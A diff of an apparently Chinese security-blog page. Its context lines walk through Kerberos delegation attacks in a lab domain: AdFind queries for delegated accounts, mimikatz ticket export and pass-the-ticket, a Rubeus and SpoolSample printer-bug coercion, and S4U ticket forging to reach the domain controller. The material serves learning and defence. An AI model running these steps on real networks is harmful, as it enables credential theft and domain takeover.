@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,委派攻击," />
+    <meta name="keywords" content="域渗透,域渗透,横向移动," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -261,35 +261,35 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">setspn -U -A priv/test win7</span><br></pre></td></tr></table></figure>
 
 <h4 id="非约束委派攻击"><a href="#非约束委派攻击" class="headerlink" title="非约束委派攻击"></a>非约束委派攻击</h4><p>设置了非约束委派的机器的编辑器属性userAccountControl的值是16进制是0x81000对应十进制528384</p>
-<p><img src="/images/notes/067/image-20220208114102000.png" alt="image-20220208114102000"></p>
+<p><img src="/images/notes/065/image-20220208114102000.png" alt="image-20220208114102000"></p>
 <p>而设置委派的用户是十进制524800，十六进制0x80200<br>查询非约束委派的主机和域内账号</p>
-<p><img src="/images/notes/067/image-20220208114102001.png" alt="image-20220208114102001"></p>
+<p><img src="/images/notes/065/image-20220208114102001.png" alt="image-20220208114102001"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">//查询非约束委派的主机</span><br><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306369)(userAccountControl:1.2.840.113556.1.4.803:=524288))&quot; cn distinguishedName　</span><br><span class="line">//查询非约束委派的账户</span><br><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306368)(userAccountControl:1.2.840.113556.1.4.803:=524288))&quot; cn distinguishedName</span><br></pre></td></tr></table></figure>
 
 <p>两台机器，一台域控，一台win7</p>
-<p><img src="/images/notes/067/image-20220208114102002.png" alt="image-20220208114102002"></p>
+<p><img src="/images/notes/065/image-20220208114102002.png" alt="image-20220208114102002"></p>
 <p>账号：win7开启有非约束委派</p>
-<p><img src="/images/notes/067/image-20220208114102003.png" alt="image-20220208114102003"></p>
+<p><img src="/images/notes/065/image-20220208114102003.png" alt="image-20220208114102003"></p>
 <p>使用winRM方法进行远程登录模拟委派连接，常见的方式还有iis，mssql连接，这里为了方便使用winRM。在域内用户上进行远程登录委派机器<br>如果登录出错可能是没有开启winRM，使用命令进行启动 winrm quickconfig</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Enter-PSSession -ComputerName 主机名或者ip</span><br></pre></td></tr></table></figure>
 
 <p>登录成功，查看ip已是属于win7主机的ip</p>
-<p><img src="/images/notes/067/image-20220208114102004.png" alt="image-20220208114102004"></p>
-<p><img src="/images/notes/067/image-20220208114102005.png" alt="image-20220208114102005"></p>
+<p><img src="/images/notes/065/image-20220208114102004.png" alt="image-20220208114102004"></p>
+<p><img src="/images/notes/065/image-20220208114102005.png" alt="image-20220208114102005"></p>
 <p>此时票据已缓存，再在win7主机上面导出票据，配置了⾮约束委派的机器在 LSASS 中缓存了⽤户的 TGT 票据可模拟⽤户去访问域中任意服务</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">清除票据命令</span><br><span class="line">mimikatz &quot;privilege::debug&quot; &quot;kerberos::purge&quot; &quot;exit&quot;</span><br></pre></td></tr></table></figure>
 
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">导出票据</span><br><span class="line">mimikatz.exe &quot;privilege::debug&quot; &quot;sekurlsa::tickets /export&quot; exit</span><br></pre></td></tr></table></figure>
 
 <p>在web账号的票据已导出</p>
-<p><img src="/images/notes/067/image-20220208114102006.png" alt="image-20220208114102006"></p>
+<p><img src="/images/notes/065/image-20220208114102006.png" alt="image-20220208114102006"></p>
 <p>得到web账号票据之后，使用mimikata导入缓存的票据</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mimikatz # kerberos::ptt C:\Users\wtf\Desktop\x64\[0;1057cb]-2-0-60a00000-web@krbtgt-WTF.COM.kirbi</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/067/image-20220208114102007.png" alt="image-20220208114102007"></p>
+<p><img src="/images/notes/065/image-20220208114102007.png" alt="image-20220208114102007"></p>
 <p>导入票据后可以访问域控主机上面的文件，也可以进行winRM登录</p>
-<p><img src="/images/notes/067/image-20220208114102008.png" alt="image-20220208114102008"></p>
-<p><img src="/images/notes/067/image-20220208114102009.png" alt="image-20220208114102009"></p>
+<p><img src="/images/notes/065/image-20220208114102008.png" alt="image-20220208114102008"></p>
+<p><img src="/images/notes/065/image-20220208114102009.png" alt="image-20220208114102009"></p>
 <h4 id="利用打印机服务漏洞-非约束委派攻击配合触发获取票据"><a href="#利用打印机服务漏洞-非约束委派攻击配合触发获取票据" class="headerlink" title="利用打印机服务漏洞+非约束委派攻击配合触发获取票据"></a>利用打印机服务漏洞+非约束委派攻击配合触发获取票据</h4><p>纯非约束性委派攻击必须要其他用户主动访问配置了非约束委派的服务或者主机，利用Windows打印系统远程协议MS-RPRN RpcRemoteFindFirstPrinterChangeNotification(Ex)强制任何运行了Spooler服务的计算机对指定的主机发起Kerberos或NTLM认证请求。<br>需要用到的工具：Rubeus.exe，SpoolSample.exe<br>win7：配置了非约束委派的主机，主机名 wtf-win7<br>2008域控：主机名 AD-Server</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">在win7上用管理员打开cmd窗口，win7使用Rubeus开启监听来自AD-Server域控主机的TGT</span><br><span class="line">Rubeus.exe monitor /interval:1 /filteruser:AD-Server$</span><br><span class="line">另起一个窗口，SpoolSample让指定机器访问WIN7进行身份验证</span><br><span class="line">SpoolSample.exe AD-Server wtf-win7</span><br></pre></td></tr></table></figure>
 
@@ -305,28 +305,28 @@
 <p>查询域内配置了约束委派的主机</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306369)(msDS-AllowedToDelegateTo=*))&quot; msDS-AllowedToDelegateTo</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/067/image-20220208114102010.png" alt="image-20220208114102010"></p>
+<p><img src="/images/notes/065/image-20220208114102010.png" alt="image-20220208114102010"></p>
 <p>查询域内配置了约束委派的账号</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">AdFind.exe -b &quot;DC=wtf,DC=com&quot; -f &quot;(&amp;(samAccountType=805306368)(msDS-AllowedToDelegateTo=*))&quot; msDS-AllowedToDelegateTo</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/067/image-20220208114102011.png" alt="image-20220208114102011"></p>
+<p><img src="/images/notes/065/image-20220208114102011.png" alt="image-20220208114102011"></p>
 <p>在已经拿到的主机server2012上，并且在server2012上收集到了配置了约束委派的域内账号及明文密码,可以利用约束委派工具拿下域控，第一生成ST服务票据</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">制作tGT票据</span><br><span class="line">tgt::ask /user:web /domain:wtf.com /password:wtf12345!</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/067/image-20220208114102012.png" alt="image-20220208114102012"></p>
+<p><img src="/images/notes/065/image-20220208114102012.png" alt="image-20220208114102012"></p>
 <p>接着制作ST票据，导入在当前目录下生成的web票据</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Tgs::s4u /tgt:TGT_web@WTF.COM_krbtgt~wtf.com@WTF.COM.kirbi /user:administrator@wtf.com /service:cifs/AD-server.wtf.com</span><br></pre></td></tr></table></figure>
 
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"> </span><br><span class="line">如果已知的是服务账号的NTLM Hash，则如下</span><br><span class="line">tgt::ask /user:用户 /domain:xxx.com /NTLM:xxxxxxxxxxxxxxxx</span><br><span class="line"> </span><br><span class="line">如果明文密码和NTLM Hash都不知道，但是得到了服务账号所在主机的权限，那么，我们可以利用mimikatz从内存中将票据导出来，然后再执行 </span><br><span class="line">Tgs::s4u /tgt:TGT_web@WTF.COM_krbtgt~wtf.com@WTF.COM.kirbi /user:administrator@wtf.com /service:cifs/AD-server.wtf.com</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/067/image-20220208114102013.png" alt="image-20220208114102013"></p>
-<p><img src="/images/notes/067/image-20220208114102014.png" alt="image-20220208114102014"></p>
+<p><img src="/images/notes/065/image-20220208114102013.png" alt="image-20220208114102013"></p>
+<p><img src="/images/notes/065/image-20220208114102014.png" alt="image-20220208114102014"></p>
 <p>利用mimikatz导入st票据</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">kerberos::ptt TGS_administrator@wtf.com@WTF.COM_cifs~AD-server.wtf.com@WTF.COM.kirbi</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/067/image-20220208114102015.png" alt="image-20220208114102015"></p>
+<p><img src="/images/notes/065/image-20220208114102015.png" alt="image-20220208114102015"></p>
 <p>在没有导入之前访问域控资源，导入之后可以访问域控主机</p>
-<p><img src="/images/notes/067/image-20220208114102016.png" alt="image-20220208114102016"></p>
+<p><img src="/images/notes/065/image-20220208114102016.png" alt="image-20220208114102016"></p>
 <p>基于资源约束委派的主机或者服务账户</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">#查询域中配置非约束委派的主机</span><br><span class="line">AdFind.exe -b &quot;DC=xie,DC=com&quot; -f &quot;(&amp;(samAccountType=805306369)(msDS-AllowedToActOnBehalfOfOtherIdentity=*))&quot; -dn</span><br><span class="line">#查询域中配置非约束委派的服务账户</span><br><span class="line">AdFind.exe -b &quot;DC=xie,DC=com&quot; -f &quot;(&amp;(samAccountType=805306368)(msDS-AllowedToActOnBehalfOfOtherIdentity=*))&quot; -dn</span><br></pre></td></tr></table></figure>
 
@@ -375,8 +375,8 @@
           </span>
           
           <span class="span--tag">
-            <a href="/tags/%E5%A7%94%E6%B4%BE%E6%94%BB%E5%87%BB/">
-              #委派攻击
+            <a href="/tags/%E6%A8%AA%E5%90%91%E7%A7%BB%E5%8A%A8/">
+              #横向移动
             </a>
           </span>
           
